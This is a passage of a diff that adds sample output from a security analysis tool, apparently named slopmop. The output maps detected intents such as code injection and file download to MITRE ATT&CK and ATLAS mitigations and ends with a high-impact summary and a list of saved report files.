+      for  CodeInjectionRequest
+  [x] M1051 Update Software                                      T1190
+      Software updates ensure systems are protected against known vulnerabilities by applying patches and upgrades provided by vendors.
+      for  CodeInjectionRequest
+  [!] M1038 Execution Prevention                                 T1059.001, T1059.003
+      Prevent the execution of unauthorized or malicious code on systems by implementing application control, script blocking, and other execution prevention mechanisms.
+  [!] M1042 Disable or Remove Feature or Program                 T1059.001
+      Disable or remove unnecessary and potentially vulnerable software, features, or services to reduce the attack surface and prevent abuse by adversaries.
+  [!] M1045 Code Signing                                         T1059.001
+      Code Signing is a security process that ensures the authenticity and integrity of software by digitally signing executables, scripts, and other code artifacts.
+  [!] M1049 Antivirus/Antimalware                                T1059.001
+      Antivirus/Antimalware solutions utilize signatures, heuristics, and behavioral analysis to detect, block, and remediate malicious software, including viruses, trojans, ransomware, and spyware.
+  [x] AML.M0039 AI Honeypots                                     AML.T0049
+      Deploy monitored decoy AI services, agents, credentials, or other resources that resemble legitimate, active assets in the external or internal environment, but serve no real business or operational functions.
+      for  CodeInjectionRequest
+  [x] AML.M0042 Threat Intelligence Program                      AML.T0049
+      A Threat Intelligence Program enables organizations to proactively collect, analyze, and share information on threats to AI and cyber systems by leveraging internal observations and external reporting.
+      for  CodeInjectionRequest
+  [x] AML.M0043 AI Agent External Resource Lifecycle Management  AML.T0072
+      Organizations should control external resources created or acquired by AI agents during execution by treating those resources as attributable, lifecycle-managed assets.
+      for  FileDownload
+  [!] AML.M0011 Restrict Library Loading                         AML.T0050
+      Prevent abuse of library loading mechanisms in the operating system and software to load untrusted code by configuring appropriate library loading mechanisms and investigating potential vulnerable software.
+  [i] AML.M0020 Generative AI Guardrails                         AML.T0102
+      Guardrails are safety controls placed between users, tools, and generative AI models to evaluate prompts, retrieved context, model outputs, and agent actions before they are accepted, executed, or shown to a user.
+      for  Commands generated by an AI agent
+  [i] AML.M0022 Generative AI Model Alignment                    AML.T0102
+      Generative AI Model Alignment is the process of training or fine-tuning a generative model to guide its output toward a set of human values, goals, or ethical principles.
+      for  Commands generated by an AI agent
+
+[x] HIGH - 7 impacts: 5 high, 2 low
+-> saved to <out>: report.txt, report.md, report.html, files.csv, trace.json, intents.csv, findings.csv, findings.json, targeted.json, exposure.csv, report.json
+-> one section: slopmop -inputdir <folder> report impact
